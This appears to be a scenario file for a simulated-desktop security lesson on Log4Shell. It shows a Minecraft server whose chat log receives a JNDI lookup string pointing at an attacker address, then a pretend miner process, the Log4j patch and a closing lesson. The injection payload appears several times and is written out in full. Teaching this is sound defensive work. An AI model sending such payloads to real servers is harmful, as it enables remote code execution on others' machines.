@@ -1,0 +1,83 @@
+# Log4Shell (December 2021). One line of text in a game chat made a Java server fetch and run an attacker's code.
+os windows
+about
+  | Log4Shell was a flaw in Log4j, a logging library inside thousands of Java programs, including Minecraft servers. Most victims saw nothing at all.
+  | This is the screen of a small server owner. A chat message was enough to make the server contact an attacker and run what came back.
+
+view server-console console
+  title Minecraft server console
+  app Minecraft Server (Java Edition)
+  size 560x340
+  line [12:01:07 INFO]: Done (4.2s)! For help, type "help"
+  line [12:03:42 INFO]: Kestrel_42 joined the game
+  line [12:03:55 INFO]: <Pip> hello everyone
+  line [12:04:10 INFO]: <Kestrel_42> ${jndi:ldap://203.0.113.9:1389/a}
+  line [12:04:10 WARN]: Lookup requested: ldap://203.0.113.9:1389/a
+  line (Fictional training copy: nothing is fetched.)
+
+program mc-server minecraft-server.jar
+  publisher Northwind Hobby Servers
+  description Minecraft server 1.17.1 (Log4j 2.14.1)
+  process javaw.exe
+  cpu 12
+  mem 1400
+  command javaw.exe -Xmx2G -jar minecraft-server.jar nogui
+  view server-console
+
+program dropper-miner miner-tmp.exe
+  publisher none
+  process svc-miner.exe
+  cpu 92
+  mem 210
+  parent javaw.exe
+  command C:\Users\Public\svc-miner.exe
+
+step A server and a chat message
+  look the server console: the chat line from Kestrel_42 that starts with ${jndi:
+  | Dana runs a small Minecraft server on her PC. A player posts a chat line that is not words at all: ${jndi:ldap://203.0.113.9:1389/a}.
+  | Log4Shell was not a file. It was a piece of text that the logging library treated as an instruction.
+file Desktop/minecraft-server.jar
+  program mc-server
+  size 41200000
+open Desktop/minecraft-server.jar
+
+step The server logs it, then looks it up
+  look the log file: the ${jndi:...} text and the Lookup line under it
+  | Log4j wrote the message into its log, and noticed the ${...} in it. It treated it as a lookup and asked the address inside to answer.
+  | Nothing appears in the game. Only the log shows it.
+file Documents/latest.log
+  | [12:03:55] [Server thread/INFO]: <Pip> hello everyone
+  | [12:04:10] [Server thread/INFO]: <Kestrel_42> ${jndi:ldap://203.0.113.9:1389/a}
+  | [12:04:10] [Server thread/WARN]: Lookup requested: ldap://203.0.113.9:1389/a
+  | [12:04:11] [Server thread/WARN]: Loading remote class from 203.0.113.9:1389
+  | (Fictional training copy.)
+open Documents/latest.log
+
+step The server runs the attacker's code
+  look Task Manager: svc-miner.exe started by javaw.exe, using almost the whole CPU
+  | The server fetched a program from the attacker's address and ran it. Attackers used this to mine coins, join botnets and install ransomware.
+  | Here a pretend miner appears, a child of the Java process.
+attack server-exploit-leak
+  | ${jndi:ldap://...} in chat
+  | server asks the attacker
+  | remote code runs
+file Downloads/miner-tmp.exe
+  hidden
+  program dropper-miner
+launch dropper-miner
+block 203.0.113.9 1389
+open taskmanager
+
+step The fix
+  look Software Update: the Log4j fix
+  | The fix was to update Log4j (2.17.1 or later) or the program that carries it. Minecraft shipped a patch within days.
+  | Many companies first had to find out which of their programs even contained Log4j.
+update Minecraft server 1.18.1: Log4j fix
+  kb LOG4J-2.17
+  size 52 MB
+  status available
+open updates
+
+lesson
+  | Keep the software you run up to date, including the libraries inside it, and ask each vendor whether it uses Log4j.
+  | Servers should not be allowed to reach out to unknown addresses: a blocked outbound connection stops this attack's second half.
